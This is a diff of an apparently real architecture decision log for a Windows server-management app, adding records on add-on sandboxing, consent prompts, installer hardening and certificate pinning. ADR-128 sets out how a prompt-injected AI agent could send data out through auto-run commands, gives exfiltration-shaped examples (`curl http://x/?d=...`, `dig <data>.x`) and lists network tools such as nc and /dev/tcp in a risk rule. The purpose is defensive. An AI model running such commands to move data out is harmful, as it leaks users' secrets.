@@ -527,6 +527,13 @@ and checks crypto, storage, typography, network classes, the AI guards and more,
   - WASM. Small ecosystem for the scripts engineers actually write.
 - **Not done:** a signed add-on catalogue / store, network denial per add-on, AppContainer.
 
+- **0.6.55 amendments (ADR-126, ADR-127):** the Low-integrity sandbox no longer reads up: every app-owned folder
+  carries a Medium "no read up" label from `LabelledFolders` (the add-ons' install folders and the browser engine's
+  stay readable; add-on data folders are in LocalLow, outside every labelled root), and a program add-on waits for the
+  start-up pass before it runs. `ui.openHost` asks once per add-on per host and remembers the answer (revocable in
+  Settings > Add-ons). AppContainer per add-on is still the stronger isolation and stays on the roadmap; add-ons can still
+  read each other's data folders.
+
 ### ADR-013 Embedded Remote Desktop (2026-10-18)
 - **Problem:** Remote Desktop opens an external mstsc window, outside the tabs, panes, screenshots, incidents and
   audit. The spec wants it embedded, with pop-out and full screen that don't drop the session, fit modes, special keys,
@@ -687,7 +694,7 @@ and checks crypto, storage, typography, network classes, the AI guards and more,
       - inside an open web window, each navigation and sub-resource request is checked against the rule. Without DNS, unknown names are blocked.
     - **AI:** `AiClient.Blocked()` reports offline-mode blocking, so buttons grey out with the reason. The HTTP layer still enforces it.
     - **Add-ons:** they are separate programs, and the Low-IL sandbox can't deny them the network (AppContainer is a #12 follow-up). So offline mode refuses to run them unless `OfflineAllowAddons` is ticked.
-    - **Claude Code:** launched only when its Ollama endpoint is allowed. It already runs with `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC=1` / `DISABLE_TELEMETRY=1`. The CLI is another program, so this is best effort, and stated as such.
+    - **Claude Code:** launched only when its model endpoint (the Claude API with the Anthropic engine, otherwise Ollama) is allowed. It already runs with `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC=1` / `DISABLE_TELEMETRY=1`. The CLI is another program, so this is best effort, and stated as such.
   - **Visibility:**
     - an **OFFLINE MODE** badge in the status bar (click → Settings);
     - a Settings card with the switch, approved list, options and the last 50 blocked attempts;
@@ -2011,6 +2018,9 @@ and checks crypto, storage, typography, network classes, the AI guards and more,
 - **Consequences:** `LockGate` (the prompts) lives with the screens; the self-test can never raise a UAC or sign-in prompt
   (refused and reported). The run turns `LockAuditLog` off while it walks every screen; `Release051Tests` checks the
   default, the lock and its prompt.
+
+- **0.6.55 (ADR-130):** only three add-on routes actually checked their category; ADR-130 makes every bridge route
+  and `app.call` declare and check theirs.
 
 ### ADR-068 Add-ons behind UAC and policy (2026-10-21, 0.5.1)
 - **Decision:** `AddonPackages.PolicyRefusal` (`AllowAddonInstall`, `AddonBlockedIds`, `AddonAllowedIds`,
@@ -3560,3 +3570,318 @@ where the AI wrote `terminal_run` then its arguments as JSON on the next lines, 
 - **Check:** the DCX-CTL self-test: RFC 5869/7748/8439 vectors and an ML-KEM-768 exchange, the wire sizes, both sides
   deriving the same keys, the secrets wiped, and refusals of a version 1 hello and reply, a changed ML-KEM ciphertext,
   a tampered reply, a wrong key and a portal without "proto": 2 (loopback fake only; the live test is on the test VPS).
+
+## ADR-125: Red Hat Ansible Automation Platform through its API, and a private CA per connection (0.6.55)
+- **Context:** the Ansible screen runs the `ansible` CLI on a control node. Teams that run Red Hat Ansible Automation
+  Platform (or AWX) keep their inventories, credentials and job templates there, and want to launch and follow those jobs
+  from the app. AAP is usually served with a certificate from the organisation's own CA, which Windows may not trust.
+- **Decision:** one REST client (`Dcx.Infra/Infra/Aap/AapClient.cs`) used by two screens: an `aap` Infrastructure
+  provider (a self-describing kind, `ProviderKinds.All`) that lists organizations, inventories, hosts, projects, job
+  templates, workflows and recent jobs and can launch (limit, check mode), sync a project and cancel a job; and an
+  Automation Platform panel on the Ansible screen that also asks for a template's survey and launch-time passwords and
+  streams the job's events. The API is found, not configured: `/api/controller/v2/` (AAP 2.5+ behind the platform
+  gateway), then `/api/v2/` (AAP 2.4, AWX). Authentication is a Bearer token from the vault (an AAP API token or an
+  OAuth application token), read per request (ADR-096) and sent only in the Authorization header. A `next` link is
+  followed only under the API root on the same server; redirects are never followed; ids in paths are validated
+  numbers. Read-only until "Allow changes"; every launch confirms (PRODUCTION types the template's name, except check
+  mode). The audit log records template, connection, limit, mode and job id, never extra vars, survey answers or
+  passwords, which travel only in the POST body. TLS: Windows' trust, or the trust-on-first-use pin, as before; new is
+  an opt-in private root CA per connection (`ProviderConfig.TlsCaPem`, `TlsPin.ChainsToCa`): the server's certificate
+  must chain to that CA alone (`X509ChainTrustMode.CustomRootTrust`), carry the server-authentication purpose and
+  match the host name. Only a self-signed CA certificate valid today is accepted, and only the certificate is kept.
+- **Alternatives:** an "ignore certificate errors" switch (rejected: it trusts any interceptor); importing the CA into
+  the Windows store (rejected: it would trust that CA for every program and site, not one connection); basic
+  authentication with a password (rejected: AAP 2.5 discourages it, and a token can be scoped and revoked); a browser
+  OAuth sign-in (deferred: it needs a registered OAuth application and a loopback listener); running AAP jobs through
+  the CLI runner (rejected: AAP is an API, not a shell).
+- **Consequences:** a new provider kind and Ansible panel; one new stored field (public data). Revocation of
+  certificates under a private CA isn't checked (such CAs seldom publish lists this PC can reach; offline mode would
+  block them). Tested only against a fake controller so far; no live AAP instance was available.
+- **Check:** the Automation Platform self-test (fake API in both layouts; token only in the header; paging, redirect
+  and id refusals; launch, workflow, sync and cancel followed; survey and password only in the body; Stop cancels in
+  AAP) and the private CA test (generated root, intermediate and leaf certificates).
+
+## ADR-126: Mandatory "no read up" on every app-owned data folder (0.6.55)
+- **Context:** the 2026-11-17 sweep (gap 1). Program add-ons run at Low integrity (ADR-012) but as the same Windows user,
+  and Windows only stops a Low process from writing up by default. 0.6.54's review labelled the store, the logs and the
+  private cache folders (`NoReadUp`), but not the store's home (profiles, snapshots, the data pointer), the cache root
+  or the other cache folders. DarkCipher0x decided (2026-11-25): a mandatory "no read up" label on the vault, key and app data
+  folders; AppContainer per add-on stays on the roadmap.
+- **Decision:** `LabelledFolders` holds the fixed list: the store (keyring, settings), its home, the logs (each a whole
+  tree, `S:(ML;OICI;NRNWNX;;;ME)`) and the cache (`%LOCALAPPDATA%\DarkCipher Systems\ServerManagement`): its root
+  itself, without passing the label on (`S:(ML;;NRNWNX;;;ME)`), and each entry in it except the ones Low-integrity code
+  must read: `addons` (the add-ons' programs run at Low), `WebView2` / `*-webview2` and `web-*` (the browser engine's
+  sandboxed helpers). The store and the logs are labelled before the main window as before; the rest runs in the
+  background at start-up (`LabelledFolders.StartAtLaunch`), and `AddonHost.RunAsync` waits for it before a sandbox
+  starts. A folder that already carries its own label is skipped, so only the first start walks the trees. A folder
+  that can't be labelled (FAT, a network drive) is logged, kept in `NoReadUp.Failures` and shown as the "Add-on
+  isolation" row under Security & privacy; it is never silent. The add-ons' data folders
+  (`LocalLow\DarkCipher Systems\...\addons\<id>`) are outside every labelled root, so add-ons keep reading and writing
+  them. A self-test leaves the installation's folders alone (it labels only its scratch store and logs at start).
+  Folders made later in a session (the VPN configs folder, a new logs folder, an update download, the update staging
+  root) are labelled where they are made (2026-11-28 review: the start-up pass alone left them readable at Low until the
+  next start), and a folder deleted and made again is labelled again (the "done" cache is checked against its label).
+- **Alternatives:** an inheriting label on the whole cache (rejected: add-on programs and the browser engine would stop
+  working); moving the add-ons and the browser profile out of the cache (rejected for now: a migration of user data for
+  no extra protection); AppContainer per add-on (the stronger fix, ADR-012; still on the roadmap).
+- **Consequences:** Low-integrity add-ons can't read or write the vault, keyring, settings, snapshots, logs, caches or
+  update staging, and can't list the cache. Not covered (docs/SECURITY.md, known limitations): other software running
+  as the user at normal integrity is unaffected; add-ons can still read each other's data folders; no AppContainer.
+- **Rollback:** revert, then `icacls <folder> /setintegritylevel (OI)(CI)M` on each labelled root (the default label
+  allows reading up again), and `icacls <cache> /setintegritylevel M` for the cache root.
+- **Check:** the app-folders self-test (a scratch layout labelled through the same list; a real Low-integrity sandbox
+  probe is refused on the private entries, a loose file, update staging and the home's snapshots, and can't list the
+  cache, but reads and runs PowerShell in its add-on folder and reads the browser folder; the add-on data folders are
+  outside every root; a simulated labelling failure shows in the posture row), with icacls output kept as evidence.
+
+## ADR-127: ui.openHost asks once per add-on per host (0.6.55)
+- **Context:** the 2026-11-17 sweep (gap 2). With `ui.control` an add-on could open any saved host's view, including
+  a terminal that connects at once with the host's own sign-in, without the user being asked (ADR-036). DarkCipher0x decided
+  (2026-11-25): ask once per add-on per host and remember the answer, revocable in Settings.
+- **Decision:** `ui.openHost` checks, in order: the Hosts category lock (and the Commander or Notes category for those
+  views; ADR-130 covers every route), the host's item lock, then the remembered answer (`InstalledAddon.HostOpenGrants`,
+  host id to allowed or denied, in the encrypted settings, never in the add-on's folder) or, without one, the question
+  (`AddonApi.HostOpenAsker`: Allow, Deny or Cancel; it names the add-on, its publisher and version, the host and the
+  view, and warns that a terminal connects at once). Allow opens and is remembered; Deny is -32001 now and later;
+  Cancel, no answer or no main window opens nothing and remembers nothing (-32003 / -32000). Settings > Add-ons lists
+  the answers under "Hosts it may open" with Revoke for each. The answers go with the add-on when it is removed,
+  are cleared when an update changes its publisher or signer (`SameOrigin`), and a host's answers go when it is deleted
+  (Hosts screen and `hosts.remove`; answers for hosts that no longer exist are also dropped when listed). Allowed,
+  denied, cancelled, revoked and opened are audited.
+- **Alternatives:** asking on every call (rejected: an add-on that opens hosts as its job would be unusable); one
+  answer per add-on for all hosts (rejected: too broad for a terminal that signs in); a new permission instead of
+  the question (rejected: permissions are granted at install, before the user knows which hosts it will want).
+- **Consequences:** an allowed add-on can open that host's terminal again without asking, until the answer is revoked
+  (docs/SECURITY.md, known limitations).
+- **Check:** the ui.openHost self-test (cancel stores nothing; allow opens twice with one question; deny is remembered;
+  another host asks on its own; revoke asks again; a locked host and the Hosts category are refused before any
+  question; deleting the host and reinstalling the add-on start without answers; the answers are audited).
+
+## ADR-128: A command that can reach the network is never read-only (0.6.55)
+- **Context:** the 2026-11-17 security sweep (gap 3). With "Auto-run read-only commands in the target session" on (ADR-034),
+  `curl`, `wget`, `ping`, `dig` and the like counted as read-only, so a prompt-injected AI Engineer could carry data out in
+  a GET or a DNS name (`curl http://x/?d=...`, `dig <data>.x`) without a review. DarkCipher0x decided (2026-11-25): any command
+  that can reach the network always goes to review.
+- **Decision:** `CommandRisk.NetworkReach` is a fixed rule table, checked after the other rules. Three kinds of entry:
+  programs that always reach the network (curl, wget, Invoke-WebRequest / iwr, Invoke-RestMethod / irm, BITS, nc / ncat /
+  socat, ssh / scp / sftp / rsync, ftp / tftp / telnet, ping / traceroute / tracert / tracepath / mtr / pathping, nslookup /
+  dig / host / Resolve-DnsName, Test-Connection / Test-NetConnection, PowerShell remoting, kubectl / helm / oc, ceph and
+  others); programs that do with some arguments (git clone / fetch / pull / push / ls-remote, certutil URL verbs, openssl
+  s_client, docker / podman with a remote host or a registry verb, virsh -c, systemctl -H, getent hosts, dnf / yum without
+  -C, net use / view, network mounts); and shapes anywhere in the command (/dev/tcp and /dev/udp, .NET network classes,
+  -ComputerName / -CimSession / -Session / -Uri, WS-Man, UNC paths). Names match without case, without `.exe` and without
+  their folder. Every part of a block (; && || | and new lines) is judged, and so are the scripts inside it (sh -c,
+  powershell -Command, cmd /c, $( ) and backticks). A match sets `RiskAssessment.Network` and raises the level to Change
+  with the reason; `TerminalBridge.WhyNotAuto` answers "it can reach the network" before anything else. Programs that
+  aren't on the read-only list were already a change, so an unknown command can't slip through.
+- **Alternatives:** an allow-list of hosts for auto-run (rejected: DNS and ICMP carry data to any name or address);
+  blocking only arguments that look like data (rejected: easy to disguise); removing auto-run (rejected: read-only local
+  diagnosis is what the setting is for).
+- **Consequences:** `ping -c 3`, `dig`, `kubectl get` and `git fetch` now go to review on every target, even with
+  auto-run on. The classifier is a rule list, not a sandbox; the review prompt is the real safeguard (docs/SECURITY.md).
+  Not listed: `pvesh`, which talks to the local API but can be forwarded to another cluster node.
+- **Check:** the command-risk self-test (one positive per table entry, plus case, `.exe`, full paths, pipes, nested shells
+  and substitutions; local reads stay read-only) and the AI Engineer auto-run test (`ping -c 3 1.1.1.1` now goes to
+  review).
+
+## ADR-129: The staged installer: a held handle and a fresh locked-down run folder (0.6.55)
+- **Context:** the 2026-11-17 sweep (gap 5). `Updater.LaunchInstaller` copied the verified package into
+  `%LOCALAPPDATA%\DarkCipher Systems\ServerManagement\update-ready`, verified it there and started it, but nothing stopped
+  the copy from being replaced between the check and the start (TOCTOU), and the folder was reused with inherited ACLs.
+  DarkCipher0x decided (2026-11-25): hold a handle that denies write and delete from verification until the installer process
+  has started, and recreate the staging folder fresh with restrictive ACLs on every run.
+- **Decision:** `Updater.Stage` (1) refuses a file name that isn't a plain file name; (2) refuses a staging root that
+  is a link (junction or symbolic link), removing the link only and auditing it, and deletes earlier runs; (3) creates
+  `update-ready\<random>` with a protected DACL (this user, SYSTEM and Administrators, full control, nothing inherited)
+  and the ADR-126 "no read up" label, and refuses it if it isn't protected; (4) copies the package in with
+  `FileMode.CreateNew`, closes it and re-opens it with `FileAccess.Read` and `FileShare.Read` (nobody can write, rename
+  or delete it from here); (5) verifies size, SHA-256 and the setup header through that handle (`Verify(..., held)`),
+  and Authenticode and the MSI properties on the path while it is held. Any failure deletes the run folder and throws.
+  `LaunchInstaller` starts the installer from the run folder; a setup program's handle is released once it has started
+  (Windows maps a running program's file and refuses writes); for an MSI the handle is held until msiexec exits or the
+  app does (`HoldUntilExit`).
+- **Alternatives:** verifying again after the start (rejected: too late); copying into a folder only SYSTEM can write
+  (rejected: needs elevation before the user has agreed to the install); passing the open handle to the installer
+  (rejected: neither msiexec nor the setup program accepts one).
+- **Consequences:** msiexec opens a package held this way: an always-failing test MSI launched with `/qn` while held
+  was cached by the Windows Installer service and stopped at its launch condition (exit 1603), and the control with an
+  exclusive handle failed with 1619. Nothing was installed. The test hooks `StagingRootOverride` and
+  `AfterStagingCopy` exist for the self-test only. Not covered: what the setup program does with its own temporary files
+  after it starts.
+- **Check:** the staged-installer self-test (in a scratch root: write, delete and rename of the held copy fail; the run
+  folder's DACL is protected with exactly the three entries and none for Users, Authenticated Users or Everyone, and
+  icacls shows the label; a new run folder per launch; a copy changed between copy and re-open fails its SHA-256 and
+  its folder is deleted; a junction as the root is refused and removed without being followed; a path as the file name
+  is refused).
+
+## ADR-130: Category locks on every add-on route (0.6.55; bug fix of ADR-067)
+- **Context:** the 2026-11-17 sweep (gap 6). ADR-067 says a category lock guards "the local API and add-on routes
+  into it", but only `ui.open`, `hosts.list` and `notes.search` checked one; the other bridge routes and `app.call`
+  (any app capability) didn't. The local API was already consistent (every route but `status` checks its category).
+  DarkCipher0x decided (2026-11-25): enforce organisation category locks on add-on API routes.
+- **Decision:** every bridge route declares its categories in one table (`AddonApi.RouteCategories`): fixed ones
+  (hosts, notes, incidents, credentials), ones resolved from the call (a host's: Hosts, plus Team for a library host;
+  `ui.open`: the screen's; `ui.openHost`: the host's plus Commander or Notes for those views; `terminal.screen`: the
+  session's saved host), or an explicit none (`app.info`, `app.capabilities`, `ui.notify`, `files.pick`, and `app.call`,
+  which is checked per capability). `AddonHost.Call` refuses a locked category with -32001 before the handler runs; a
+  known route that declares nothing is refused too. A credential picked for `credentials.request` is also checked
+  against its own categories (Team, Bitwarden, Password Safe). `Capabilities.RunAsync` checks the capability's
+  categories (`Capabilities.CategoryTable`, or the capability's own `LockCategories`; a module add-on's tools touch
+  none) for `addon:` and `api` callers and refuses one that declares nothing. The app's own screens and AI are
+  unchanged (the screens guard them, ADR-067).
+- **Alternatives:** a check inside each handler (rejected: that is how routes were missed); deriving categories from
+  permission names (rejected: permissions and lock categories don't line up, e.g. `ui.control`).
+- **Consequences:** a new route or capability must declare its categories, or add-ons can't call it and the
+  self-test fails. Not covered: a local shell's `terminal.screen` and terminal tools have no lock category (there is
+  none for local terminals); item locks still cover hosts, credentials and notes.
+- **Check:** the category-lock self-test (every route and capability declares valid categories; for each route and
+  category a lock refuses it with -32001 and unlocking lets it through; `app.call` `list_hosts` is refused for add-ons
+  and the local API while Hosts is locked).
+
+## ADR-131: Update manifest freshness: a signed issued-at time (design only; ships in the release after 0.6.55)
+- **Context:** the 2026-11-17 sweep (gap 4). The update information is signed (ADR-079, the hybrid signature of
+  ADR-090) and the app never offers a downgrade, but it can't tell whether it is being shown an older, still validly
+  signed manifest: a rollback to an older release's information, or a frozen one that hides a newer release. DarkCipher0x
+  decided (2026-11-25), for the release after 0.6.55: a signed issued-at timestamp; refuse any manifest older than the
+  newest the app has accepted; warn, not refuse, when the newest is more than 60 days old; no hard expiry.
+- **Decision (not implemented in 0.6.55):** `issuedAt` (UTC, ISO 8601 with `Z`) goes inside the signed payload, so
+  both signatures cover it; `tools/sign-update.ps1` writes it at signing time. The newest accepted value is kept in the
+  encrypted settings. A manifest older than it is refused ("older than update information this PC has already
+  seen: possible rollback"); an equal one is accepted (the same manifest checked again). Once a manifest with
+  `issuedAt` has been accepted, one without it is refused. When the newest accepted value is more than 60 days old at
+  check time, Settings > Updates warns that the update information may be frozen; nothing is refused for its age.
+- **Open for DarkCipher0x:** an `issuedAt` more than 24 hours in the future. The architect's proposal is to warn and store it.
+  Dev's note: storing it would make every later, correctly dated manifest "older" and refuse it until that date (a
+  wrong clock on the signing PC would freeze updates on every PC that saw it). Alternatives: refuse it, or warn and
+  store at most "now + 24 h".
+- **Consequences:** until this ships, docs/SECURITY.md lists update freshness as a known limitation.
+- **Check (planned):** self-test with the test keys: older refused, equal accepted, missing after one with it
+  refused, the 60-day warning, and the future-time rule once decided.
+
+## ADR-133: The portal chip and fill sign-in need positive proof about the page in the main frame (0.6.55)
+- **Context:** four rounds of fixes (2218d5c to bcea895) inferred "Secure" from the absence of a certificate-error event,
+  and tester kept finding routes where WebView2's remembered AlwaysAllow (per host and certificate, not per port) let
+  an unpinned port load silently and show "Secure" with fill allowed: the same certificate on another port, a script
+  navigation to an address over 2,048 characters that left restart state stale, and others. The restart design also
+  turned a form POST into a GET and lost navigations. Reviewer's rule: Secure or Pinned only on positive proof about the
+  current page, otherwise neutral with fill refused. Architect decision (2026-11-26).
+- **Decision:** the proof comes from the DevTools Protocol (`BrowserView.Proof.cs`). `Page.enable`, `Network.enable`
+  and `Security.enable` per view; if any fails, nothing is ever proven (no lock, https fill refused).
+  - A record opens when the main frame commits (`Page.frameNavigated` without `parentId`): its URL, parsed with
+    System.Uri (refused over 8,192 characters), and its loaderId. It is bound to the main frame's Document response
+    (`Network.responseReceived`, type Document) with the same loaderId, the same frame and the same address (parsed
+    parts: scheme, host:port, path and query), which gives the response's security state and certificate subject.
+  - `Security.visibleSecurityStateChanged` carries no URL or loaderId. The first one after the commit fills the record
+    (securityState, `certificateNetworkError`, the leaf DER). The leaf is parsed with X509Certificate2, and its subject,
+    issuer, validity (from and to) and SAN list must all equal the bound response's `securityDetails`; any mismatch
+    leaves the page Unverified. Later ones for the same page can only lower it (a different leaf or a new error). A
+    navigation that starts drops the record, so a pending, failed or superseded load is never proven. No security report
+    within 5 s of NavigationCompleted: the page stays Unverified, and a later report doesn't count.
+  - A page that loaded on an allowance WebView2 reused (its proof shows a certificate error and no matching pin for its
+    host:port) is replaced by the app's refusal page, which names the host:port and the certificate. The bar and chip
+    keep naming that address (Untrusted or CERTIFICATE CHANGED), so no navigation is lost or misattributed.
+  - Chip: **Pinned** = SHA-256 of the leaf equals the pin for that exact host:port. **Changed** = a pin exists and
+    differs. **Secure** = securityState "secure" in both the response and the visible state, and no certificate error,
+    with no pin; a self-signed certificate (any port, pinned or not) therefore never shows Secure. **Untrusted** = a
+    certificate error and no pin. Anything missing, out of order or inconsistent: **none** ("not verified").
+  - Fill sign-in re-parses the address it is about to fill (missing, over 8,192 characters or unparsable: refused)
+    and compares scheme and host:port, as parts, with the verified record.
+  - Trust: a certificate is offered only from the main frame's own refused request (a refused sub-resource is
+    blocked quietly), or from the proof of the page being shown (a page loaded on a reused allowance). The pin is that
+    certificate for that host:port, and the address is reloaded with `Navigate` as a GET: a POST is never sent again.
+  - Navigation is never cancelled, restarted or replayed for certificate reasons. Clearing WebView2's decisions after
+    each page (4eb69a3) is dropped: it fired too late to matter (the spike showed the reused page loading before it) and
+    only added timing interactions.
+- **The 2,048-character cut:** `Portals.ValidateUrl` (`Dcx.Browser/Browser/PortalBrowser.cs`, `MaxUrl = 2048`) refuses
+  longer addresses in `BrowserView.Go()`, but not in `NavigationAllowed` or script navigation. The old restart path
+  called `Go()`, so an overlong restart silently didn't happen. The proof uses the committed URL itself, so that cap no
+  longer touches the security state; Trust reloads with `Navigate`, so it isn't cut either. The 2,048 cap is an input
+  limit for the address bar, not a security boundary: the proof has its own cap of 8,192.
+- **Spike (2026-11-26, SDK 1.0.2903.40 on the installed Evergreen runtime):** every main-frame load gave
+  requestWillBeSent, then the certificate event if any, then responseReceived, frameNavigated, visibleSecurityStateChanged
+  and NavigationCompleted, in that order; in 12 rapid script navigations between ports with different certificates every
+  security event followed its own commit and carried that page's leaf. `certificateNetworkError` is present (with
+  securityState insecure-broken) for every allowed self-signed page, including silent reuse. `Network.getCertificate`
+  is not bound to a load (it returned nothing for a page just loaded) and isn't used.
+- **Alternatives:** inferring from the absence of an error event (rejected: the defect); cancelling and restarting
+  navigations (rejected: POSTs and lost navigations); `Network.getCertificate` (not bound to a load); a profile per
+  host:port (ADR-132, defence in depth, needs DarkCipher0x).
+- **Consequences:** the DevTools domains are experimental: if Chromium changes them the chip fails closed (never a
+  lock), it can't start claiming security. Not covered: a page that loaded on a reused allowance is replaced, but only
+  after it loaded: its scripts ran and its request (a POST included) had reached that host:port, as had the sub-resources,
+  frames and WebSockets it opened. Only a fresh WebView per self-signed host:port prevents that (ADR-132). The
+  "Secure" case with a certificate Windows trusts is a manual check until DarkCipher0x approves a test root in a trust store.
+  Residual: a late event could only be misattributed between two certificates that agree on subject, issuer, validity
+  and SAN list (not observed; the leaf comparison with the pin still applies).
+- **Check:** the portal self-test: a verified proof binds the pinned page's leaf; a mismatched loaderId, issuer or validity
+  (test hooks), a missing security event, no report within 5 s and a late event from another page leave the page
+  unverified with fill refused (mutations that loosen the loaderId or subject binding fail it); a 2,100-character
+  address still verifies and an 8,300-character one never does; the same certificate on another port, loaded on the
+  reused allowance, is replaced by the refusal page naming that port (asserted on the proof record) and is Pinned after
+  Trust; a refused POST trusted afterwards reaches the server only as a GET; plus every earlier case (B, A, B, the
+  overlong script route, two pinned ports, POST method, 404 over a pin, failed and pending loads).
+
+## ADR-132: A browser profile per pinned host:port (0.6.55; accepted, DarkCipher0x 2026-11-29)
+- **Context:** WebView2 remembers an AlwaysAllow certificate decision per host and certificate, not per port. In
+  0.6.55 a pin for `host:A` could silently cover the same self-signed certificate on `host:B`. 0.6.55 closes it for
+  the page itself: the decisions are cleared after each top-level page, so every new connection is decided for its own
+  host:port; a host with a self-signed allowance never shows "Secure" and fill is refused there; nothing is cancelled
+  or restarted (an earlier restart design broke form POSTs and navigation). Still open (docs/SECURITY.md): images,
+  scripts, frames and WebSocket connections that a page on A opens to B while it loads can reuse A's allowance.
+- **Proposal (reshaped after the spike):** WebView2's AlwaysAllow memory is per tab (per WebView), not per profile
+  (4 of 4 runs). So instead of a profile per host:port, a tab that moves to another self-signed host:port gets a fresh
+  WebView in the SAME profile (cookies and sign-ins stay per environment; ADR-032 unchanged). The new view raises its
+  own certificate event, so a reused allowance can never load another port's page, run its scripts or send it a request.
+- **Costs (for DarkCipher0x):** a tab moving between self-signed ports gets a new view each time: its back/forward history
+  starts again and the old page's state is gone; about one renderer per view in use. For context, the spike measured a
+  whole profile at about 1 process and 58 MB with a page open, and `CoreWebView2Profile.Delete()` works, but profiles
+  are no longer needed.
+- **Considered and not chosen for 0.6.55:** a `WebResourceRequested` filter on hosts with a self-signed allowance,
+  refusing subresources to other ports. The filter runs before any connection, so it can't see which certificate B
+  will present: it could only block other ports wholesale, which also blocks content that Windows trusts, and it
+  doesn't see WebSocket connections. Kept as a possible stop-gap if DarkCipher0x prefers it to separate profiles.
+- **Spike results (2026-11-26, WebView2 SDK 1.0.2903.40 on the installed Evergreen runtime; one run each):**
+  | Question | Result |
+  |---|---|
+  | (c) Is the AlwaysAllow memory per profile? | No, per tab, in 4 of 4 runs (one first spike, then three rounds on the ADR-133 build with fresh ports): only the tab that had accepted A loaded the unpinned port B silently; a new tab in the same profile and a new tab in another profile each raised their own certificate event for B and refused it. Separate profiles aren't needed; a fresh WebView per self-signed host:port is enough. |
+  | (d) What do profiles cost, and can they be removed? | About one msedgewebview2 process and 58 MB working set per extra profile with a page open (2 profiles: 22 processes, 644 MB; 5: 25, 818 MB; back to 21 and 613 MB after closing). `CoreWebView2Profile.Delete()` works: the profile folder was gone 4 s after Delete and closing its tab. |
+- **Status:** accepted (DarkCipher0x, 2026-11-28: bring the reviewed work into the next build; 2026-11-29: a browser profile per pinned host:port before building 0.6.55). Since ADR-133 the chip and fill never rely on this memory, and a page loaded on a reused allowance is replaced by the refusal page.
+- **Correction (2026-11-28 review, measured in the self-test):** the memory is per browser session (profile), not per view.
+  Every view clears the session's decisions when it starts (`ClearServerCertificateErrorActionsAsync`, which acts on all
+  views of the session), so the spike's "a new tab raised its own event" and the self-test cases that each open a fresh
+  view could not tell the two apart. With a general view already open in another tab when A's bound view accepts its pin,
+  that general view's iframe, image, script, stylesheet and fetch requests reached another port and an unpinned port of
+  the same host presenting A's certificate (5 requests each); a WebSocket from A's bound view did too (WebSockets pass no
+  `WebResourceRequested`). A port with its own certificate received nothing. Only a server holding A's private key is
+  reached (the same device, or a stolen key), and the chip and fill stay safe (ADR-133). What 0.6.55 does protect: AlwaysAllow
+  only in the view bound to that host:port for its pin; a bound view refuses other-port sub-resources before sending;
+  pages move between host:ports only into fresh views; POSTs and redirects across host:ports are never sent or followed.
+  The self-test recorded both (`adr132-session.txt`); the decision below closes the first.
+- **Decision (DarkCipher0x, 2026-11-29, before building 0.6.55):** a browser profile per pinned host:port. A view whose page is an
+  https host:port with a pin runs in a WebView2 profile of that pin's own, `dcxpin-<pin id>-<8 hex>`: the pin's id is 16
+  random hex given at every trust (`WebCertPin.ProfileId`), the 8 hex are of the SHA-256 of the base profile (the
+  environment's or a named one; an incognito tab's pinned views use `<incognito tab>-pin-<pin id>`, InPrivate). Nothing
+  readable and no clock time in the name; every trust is a new profile, so a deleted one's name is never reused, and
+  whether a profile's pin still exists is read from its name (the start-up clean-up keeps a current pin's profiles from
+  any base). `dcxpin-` can't be a base profile name (those start `dcx-`). AlwaysAllow is returned
+  only in that profile, for that certificate; every other profile answers every certificate error with Cancel (the
+  refusal page offers Trust). Moving to another pinned host:port, or away from a pinned one, opens a fresh view in the
+  right profile in the same tab (a GET; any other method is refused, never converted). A pop-up shares its opener's
+  profile (WebView2 needs that) and its binding. A pin replaced or forgotten closes that profile's views and deletes the
+  profile (`CoreWebView2Profile.Delete`) once nothing uses it; pin profile folders no current pin uses are removed before
+  the first portal view of a run (a removed bookmark or environment leaves its pin profiles for that clean-up). Every
+  view still clears its profile's decisions when it starts. Sign-in for a pinned portal lives in its own profile.
+- **Measured (2026-11-29 self-test, WebView2 runtime 158):** with a general tab already open when A's bound view is
+  trusted, that tab's iframe, image, script, stylesheet, fetch and WebSocket requests to another port and an unpinned port
+  presenting A's certificate, and to a port with its own certificate: 0 requests (5 each before). One more profile cost
+  about one browser process and 50 MB (9 processes / 372 MB with A's tab, 10 / 423 MB with a general tab too). A pin
+  change deleted the old profile; the start-up clean-up removed an unused one and kept the live and other profiles.
+- **What remains (accepted, docs/SECURITY.md):** A's own profile holds A's allowance for its host and certificate on any
+  port, and a WebSocket passes no `WebResourceRequested`: a secure WebSocket from the pinned page itself, a same-origin
+  frame or a dedicated worker reaches another port presenting A's certificate (2 of 2 attempts each; a shared worker
+  didn't connect, a service worker never finished registering). A DevTools rule (`Network.setBlockedURLs` with
+  `urlPatterns`, also given to each auto-attached worker) was built and measured: it blocked none of them on runtime 158,
+  so it was removed. Only a
+  server holding A's private key (the same device, or a stolen key) is reached, and only by A's own page. Blocking every
+  secure WebSocket from pinned pages would close it but breaks device consoles on their own port (noVNC); DarkCipher0x chooses
+  between accepting this and that block.
